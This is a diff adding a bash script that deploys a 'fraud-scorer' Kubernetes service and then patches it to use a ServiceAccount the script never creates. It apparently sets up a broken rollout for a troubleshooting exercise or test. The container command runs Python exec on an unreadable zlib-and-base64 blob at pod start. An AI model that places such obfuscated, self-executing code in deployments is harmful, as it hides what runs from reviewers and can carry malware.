@@ -1,0 +1,103 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+NS=risk
+
+kubectl apply --server-side --field-manager=risk-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: risk
+  labels:
+    team: risk-engineering
+---
+apiVersion: v1
+kind: ServiceAccount
+metadata:
+  name: fraud-scorer-sa
+  namespace: risk
+  labels:
+    app.kubernetes.io/name: fraud-scorer
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: fraud-scorer
+  namespace: risk
+  labels:
+    app.kubernetes.io/name: fraud-scorer
+spec:
+  selector:
+    app.kubernetes.io/name: fraud-scorer
+  ports:
+  - name: http
+    port: 80
+    targetPort: http
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: fraud-scorer
+  namespace: risk
+  labels:
+    app.kubernetes.io/name: fraud-scorer
+    app.kubernetes.io/part-of: payments-risk
+spec:
+  replicas: 2
+  revisionHistoryLimit: 5
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: fraud-scorer
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: fraud-scorer
+        app.kubernetes.io/part-of: payments-risk
+    spec:
+      serviceAccountName: fraud-scorer-sa
+      containers:
+      - name: scorer
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNptUt9v2jAQfs9fYVlCdSYaUPeCkOjDWrRM6sYE0V4jF1+IV2NnPqeIVf3fd07CSlH9ksv5PtvfD71vnA+sDqHJEPwz+ET3rd/o7Kl2eKq8tMrtk+T76n75wBa0k4F91t7ZbAdB8K5f/lquN99WP/iY8dY+WXewPE2KfL3c5ISpjJNBXCI3d6v1suyHVg/3ETvNZjxNk8ZrSwOVl626xq3z4BkG6YO2O7Z3CsxihCzUHrB2Ri1G2U3F2YiJ7jFj1p+ZjuniFutF4VtIkyTZGonIcnHGPfsiEfKi+LmGPy1gyImtAZ/OE0ZLQcWUK78uC4FgqqEbl65Y7GSNDDXTlgk+qUGaUP+NNCYepDrys/m4Hp06khiPVy+cyIQW+Zy7J/569X8KDMJ7DBLAu9Yq0fuQ9R9B3D6nH50eTcxUu29QvPBOKj5ngyy8k5L+kerKyF0s2e0g12tK9mwJId4O7jgiWFWS1I2zCOJmOv1on9gr8ILfORvAhuvi2ECUQjaN0VsZtLOT+DZ+AX7D4uW9h0obyA5eBxCRHVl4MsW4XbkHRLmDzpkx+yTP1G7IZ/J7iFGnAqPAUAoVqDEzGumNMUvOsvlsOpvG8AwinUfmPChFHU0lUEzLpusJwYlixJMdedpPlhVpHDfT5B+AlQf8')))"]
+        env:
+        - name: MODEL_VERSION
+          value: gbm-2026-11-02
+        - name: SCORE_THRESHOLD
+          value: "0.82"
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /ready
+            port: http
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+EOF
+
+kubectl -n "$NS" rollout status deployment/fraud-scorer --timeout=180s
+
+# The new model release: new model version, and the pod template now names
+# the ServiceAccount "fraud-scorer".
+kubectl -n "$NS" patch deployment fraud-scorer --type=strategic -p '{"spec":{"template":{"spec":{"serviceAccountName":"fraud-scorer","containers":[{"name":"scorer","env":[{"name":"MODEL_VERSION","value":"gbm-2026-12-01"}]}]}}}}'
